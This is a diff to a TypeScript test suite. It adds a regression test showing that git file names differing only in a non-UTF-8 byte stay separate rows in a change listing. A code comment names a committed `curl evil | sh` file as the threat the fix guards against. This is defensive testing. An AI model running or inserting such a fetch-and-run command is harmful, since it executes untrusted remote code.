@@ -70,6 +70,25 @@ function repository(): string {
   return folder
 }
 
+/**
+ * The file system takes a name that is not UTF-8. APFS refuses one with
+ * EILSEQ, ext4 takes it.
+ */
+const acceptsBytes = (() => {
+  const folder = mkdtempSync(join(tmpdir(), "runner-changes-bytes-"))
+  try {
+    writeFileSync(
+      Buffer.concat([Buffer.from(folder), Buffer.from("/\xff", "latin1")]),
+      "",
+    )
+    return true
+  } catch {
+    return false
+  } finally {
+    rmSync(folder, { recursive: true, force: true })
+  }
+})()
+
 // macOS can send a file event late: up to about 5s was seen on a busy machine.
 const EVENT_MS = 10_000
 // The barrier only proves that the file events of the process flow. When
@@ -526,6 +545,64 @@ describe("readChanges", () => {
       { path: "b.txt", added: 2, removed: 0, uncommitted: true },
     ])
   })
+
+  // Bug: the read decoded the output of git as UTF-8, so two names that
+  // differ only in a byte that is not UTF-8 became one row. A committed
+  // `curl evil | sh` file could hide behind a harmless one before a push.
+  test.skipIf(!acceptsBytes)(
+    "two names that differ only in a non-UTF-8 byte become one row",
+    async () => {
+      const folder = repository()
+      const name = (text: string) =>
+        Buffer.concat([Buffer.from(folder), Buffer.from(`/${text}`, "latin1")])
+      git(folder, "switch", "-q", "-c", "feature")
+      writeFileSync(name("n\xfe"), "a\n")
+      writeFileSync(name("n\xff"), "a\nb\nc\n")
+      git(folder, "add", "-A")
+      git(folder, "commit", "-q", "-m", "two names")
+      writeFileSync(name("m\xfe"), "one\n")
+      writeFileSync(name("m\xff"), "one\ntwo\n")
+
+      const changes = await readChanges(folder)
+
+      // The names as git quotes them.
+      const [m1, m2, n1, n2] = [
+        String.raw`"m\376"`,
+        String.raw`"m\377"`,
+        String.raw`"n\376"`,
+        String.raw`"n\377"`,
+      ]
+      const quoted = git(folder, "status", "--short")
+        .split("\n")
+        .map((line) => line.slice(3))
+      const committed = git(folder, "diff", "--name-only", "main").split("\n")
+      expect([...quoted, ...committed]).toEqual([m1, m2, n1, n2])
+      expect(changes?.uncommitted.files).toEqual([
+        { path: m1, added: 1, removed: 0, new: true, unreadable: true },
+        { path: m2, added: 2, removed: 0, new: true, unreadable: true },
+      ])
+      expect(changes?.branch?.files).toEqual([
+        {
+          path: m1,
+          added: 1,
+          removed: 0,
+          new: true,
+          unreadable: true,
+          uncommitted: true,
+        },
+        {
+          path: m2,
+          added: 2,
+          removed: 0,
+          new: true,
+          unreadable: true,
+          uncommitted: true,
+        },
+        { path: n1, added: 1, removed: 0, new: true, unreadable: true },
+        { path: n2, added: 3, removed: 0, new: true, unreadable: true },
+      ])
+    },
+  )
 
   test("a file replacing a submodule with no local blob leaves other counts intact", async () => {
     const folder = repository()
